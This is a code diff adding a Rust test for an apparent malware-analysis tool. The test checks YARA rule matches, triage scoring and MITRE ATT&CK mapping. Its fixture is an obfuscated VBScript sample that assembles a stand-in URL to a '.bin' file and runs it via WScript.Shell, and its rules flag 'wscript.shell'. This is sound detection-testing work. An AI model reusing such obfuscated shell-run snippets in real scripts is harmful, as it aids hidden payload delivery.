@@ -1053,3 +1053,105 @@ fn what_is_kept_out_of_sight_is_brought_out() {
     assert_eq!(shortcut["file_type"], "script");
     assert_eq!(ids(&shortcut)[0], "setting_content_command");
 }
+
+#[test]
+fn rules_are_matched_and_techniques_are_named() {
+    let folder = folder("rules");
+    let script = folder.join("get.vbs");
+    fs::write(
+        &script,
+        "a = \"htt\"\r\nb = \"p://one.exam\"\r\nc = a & b & \"ple.test/a.bin\"\r\nCreateObject(\"WScript.Shell\").Run c\r\n",
+    )
+    .unwrap();
+    let rules = folder.join("own.yar");
+    fs::write(
+        &rules,
+        r#"rule names_the_host {
+            meta:
+                description = "Names a host that is watched"
+                weight = 9
+            strings:
+                $host = "one.example.test/a.bin"
+            condition:
+                $host
+        }
+        rule runs_a_shell { strings: $a = "wscript.shell" nocase condition: $a and filesize < 1MB }
+        rule is_a_program { condition: uint16(0) == 0x5A4D }"#,
+    )
+    .unwrap();
+    let run = |rules: Option<&Path>, name: &str| {
+        let reports = folder.join(name);
+        let mut command = analyzer();
+        command.arg(&script).arg("-o").arg(&reports).arg("--iocs");
+        if let Some(rules) = rules {
+            command.arg("--rules").arg(rules);
+        }
+        let output = command.output().unwrap();
+        (output, reports)
+    };
+
+    let (output, reports) = run(None, "without");
+    assert!(output.status.success(), "{}", text(&output));
+    let without = json(&saved(&reports, ".json")[0]);
+    let (output, reports) = run(Some(&rules), "with");
+    assert!(output.status.success(), "{}", text(&output));
+    let with = json(&saved(&reports, ".json")[0]);
+
+    // The host is nowhere in the file: the rule matches what the script builds
+    let indicators = with["document"]["indicators"].as_array().unwrap();
+    let of = |id: &str| indicators.iter().find(|indicator| indicator["id"] == id);
+    let host = of("rule_names_the_host").unwrap();
+    assert_eq!(host["weight"], 9);
+    assert_eq!(
+        host["description"],
+        "The rule names_the_host matches: Names a host that is watched"
+    );
+    assert_eq!(
+        host["evidence"],
+        serde_json::json!(["unpacked text (resolved text): $host at 0x7"])
+    );
+    assert_eq!(
+        of("rule_runs_a_shell").unwrap()["evidence"],
+        serde_json::json!(["the file: $a at 0x4b"])
+    );
+    assert!(of("rule_is_a_program").is_none());
+    assert_eq!(
+        with["triage"]["score"].as_i64().unwrap(),
+        without["triage"]["score"].as_i64().unwrap() + 9 + 5
+    );
+    // Nothing is saved next to the reports for the rules
+    assert!(with["extracted_to"].is_null());
+
+    // The techniques that the indicators stand for
+    assert_eq!(
+        without["triage"]["attack"],
+        serde_json::json!([
+            {"id": "T1027", "name": "Obfuscated Files or Information"},
+            {"id": "T1059", "name": "Command and Scripting Interpreter"}
+        ])
+    );
+    assert_eq!(
+        without["document"]["indicators"][0]["attack"][0]["id"],
+        "T1059"
+    );
+    let report = fs::read_to_string(&saved(&reports, ".txt")[0]).unwrap();
+    assert!(report.contains("MITRE ATT&CK Techniques\n"), "{report}");
+    assert!(report.contains("T1059 Command and Scripting Interpreter"));
+    let iocs = fs::read_to_string(&saved(&reports, ".csv")[0]).unwrap();
+    assert!(
+        iocs.contains(",attack,T1027,Obfuscated Files or Information"),
+        "{iocs}"
+    );
+
+    // Rules that are not read are refused before any file is looked at
+    let broken = folder.join("broken.yar");
+    fs::write(&broken, "import \"pe\"\nrule r { condition: pe.is_dll() }").unwrap();
+    let (output, reports) = run(Some(&broken), "refused");
+    assert_eq!(output.status.code(), Some(2));
+    assert!(
+        text(&output).contains("import is not read"),
+        "{}",
+        text(&output)
+    );
+    assert!(!reports.exists() || saved(&reports, ".json").is_empty());
+}
